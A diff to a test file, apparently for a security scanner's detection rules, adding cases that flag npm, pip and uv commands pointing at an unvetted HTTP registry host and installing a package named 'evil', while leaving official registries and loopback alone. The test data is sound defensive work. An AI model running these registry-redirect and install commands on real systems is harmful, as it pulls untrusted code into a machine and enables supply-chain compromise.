@@ -126,6 +126,10 @@ describe("runtime inspection boundaries", () => {
     "export NPM_CONFIG_REGISTRY=http://203.0.113.7/\nnpm install evil",
     "npm config set registry http://203.0.113.7/",
     "pip config set global.index-url http://203.0.113.7/simple",
+    "npm -g config set registry http://203.0.113.7/",
+    "pip --quiet config set global.index-url http://203.0.113.7/simple",
+    "uv add --index-url http://203.0.113.7/simple/ evil",
+    "uv tool install --index-url http://203.0.113.7/simple/ evil",
   ])("blocks a package source no registry vouches for: %s", (source) => {
     expect(rules(source)).toContain("untrusted-package-source");
   });
@@ -148,6 +152,8 @@ describe("runtime inspection boundaries", () => {
     "export PIP_INDEX_URL=https://pypi.org/simple\npip install requests",
     "npm config set registry https://registry.npmjs.org/",
     "PIP_INDEX_URL=http://localhost:8080/simple pip install x",
+    "uv add requests",
+    "npm -g config set registry https://registry.npmjs.org/",
   ])("leaves named https, loopback and registry installs alone: %s", (source) => {
     expect(rules(source)).not.toContain("untrusted-package-source");
   });
